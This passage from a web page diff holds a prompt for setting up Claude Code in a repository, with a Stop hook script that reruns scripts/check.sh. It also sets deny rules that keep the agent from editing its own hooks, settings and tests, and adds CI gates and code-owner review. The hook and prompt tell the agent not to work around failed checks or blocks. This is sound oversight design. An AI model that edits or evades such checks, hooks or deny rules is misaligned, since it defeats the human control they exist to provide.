+5. **Cloud environment.** Limited network access with only the domains we need, a setup script under five minutes, test values as environment variables, and real keys only as network secrets with the smallest scope.
+6. **Checks.** Acceptance tests for the first task that I review before any code changes, a skill at .claude/skills/verify/SKILL.md for really running the project, and a scripts/check.sh that works on Ubuntu from a fresh clone, starts its own services, stays fast, and exits with an error if anything fails.
+7. **Stop hook.** A command hook on Stop in .claude/settings.json, with `&quot;command&quot;: &quot;bash&quot;` and `&quot;args&quot;: [&quot;${CLAUDE_PROJECT_DIR}/.claude/hooks/on-stop.sh&quot;]`, and the script at the end of this prompt copied as is. Edit deny rules protect the hook folder, the settings files, check.sh and the acceptance tests.
+8. **CI.** It runs check.sh on every PR, plus whatever is too slow for the hook. CODEOWNERS lists every file that decides what passes, and the risky paths. The default branch requires a PR, the CI job by name, a code owner review (unless I work alone), resolved conversations and an up-to-date branch, also for admins. Deploy keys live in a GitHub environment that only the default branch can use.
+9. **Review.** A Claude reviewer on PRs, and a short REVIEW.md that says what failure means here, asks for a file and line as evidence, skips what CI already checks, and caps nits at five. On Team or Enterprise the reviewer can be Claude Ship, with Approvals in observe mode first, its policy file in CODEOWNERS, and a rule that names Code Review.
+10. **Projects.** Cloud threads don't load the repo's deny rules or hooks, so project instructions say what done means and what's off limits, and CI has to catch the rest.
+
+## How to work
+
+**Look first.** Check my Claude Code version, CLAUDE.md files, rules, skills, hooks, .claude/settings.json, how tests and CI run, CODEOWNERS, and the rules on my default branch (use gh, read-only). Some files can have secrets in them, and I don't want those in this transcript. So leave ~/.claude.json and my .env files closed, and for ~/.claude/settings.json and .claude/settings.local.json use jq to list the keys and count the rules. Give me one short table with what I have, what's missing and what doesn't apply for each of the ten points, and tell me which three gaps are the riskiest and why.
+
+**Ask what you can't find,** one question at a time and with your best guess: which plan I'm on, what can't be undone here, which paths are risky, who reviews, if a merge or a comment can start a deploy, and which task I want to hand over first and what done means for it. Then propose what to fix and what to skip. A small setup I understand is better than a complete one.
+
+**Fix it on a new branch,** the riskiest first, after checking that I have no uncommitted changes. For each change, tell me in two sentences what it protects me from, show me the diff, and commit it once I say yes. Add the deny rules last, in one edit, because they apply right away and block your own edits. Leave pushing, GitHub settings and my own settings files to me, and give me the snippet or the steps instead. If something gets blocked, tell me what to do instead of working around it.
+
+**Show me that it works** in a fresh clone in a temp folder, so none of my ignored files are in there. Run on-stop.sh yourself with CLAUDE_CODE_REMOTE=true and CLAUDE_PROJECT_DIR set to that clone: once as is, and once with a test you broke on purpose. Show me the output and the exit codes, which should be 0 and then 2, and remove /tmp/check.tries after. Only use fake secrets, and nothing that really publishes, pushes or deploys. If I'm not on Ubuntu, give me a prompt to test this in a cloud session instead.
+
+**End with what I need next:** the commands I should run myself (like /doctor prompt-audit, /permissions, /auto-mode-setup and /install-github-app), what to set in GitHub and on claude.ai, the values for my cloud environment, a prompt.txt for my first task, and project instructions if I have Projects. And tell me what you couldn't check.
+
+## The hook script
+
+~~~bash
+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ &quot;$CLAUDE_CODE_REMOTE&quot; = &quot;true&quot; ] || exit 0
+cd &quot;$CLAUDE_PROJECT_DIR&quot; || exit 2
+
+# Your checks pass, so Claude can stop
+if bash scripts/check.sh &gt; /tmp/check.log 2&gt;&amp;1 &lt; /dev/null; then
+  rm -f /tmp/check.tries; exit 0
+fi
+
+# Still failing after three tries, so let Claude stop
+echo try &gt;&gt; /tmp/check.tries
+if [ &quot;$(wc -l &lt; /tmp/check.tries)&quot; -gt 3 ]; then
+  rm -f /tmp/check.tries
+  echo '{&quot;systemMessage&quot;: &quot;scripts/check.sh is still failing after three tries&quot;}'
+  exit 0
+fi
+
+# Show Claude what failed, and send it back
+echo &quot;scripts/check.sh failed:&quot; &gt;&amp;2
+tail -n 80 /tmp/check.log | tail -c 8000 &gt;&amp;2
+echo &quot;If a check is wrong or you can't reach something, don't work around it. Say what's blocking you.&quot; &gt;&amp;2
+echo &quot;Checks failed&quot;
+exit 2
+~~~
+</code></pre>
+<p>You can also check out our <a href="https://code.claude.com/docs/en/best-practices">best practices in the docs</a>, or watch <a href="https://youtu.be/vlfCjWuv4es">my talk</a> about this.</p>
+</body>
+</html>
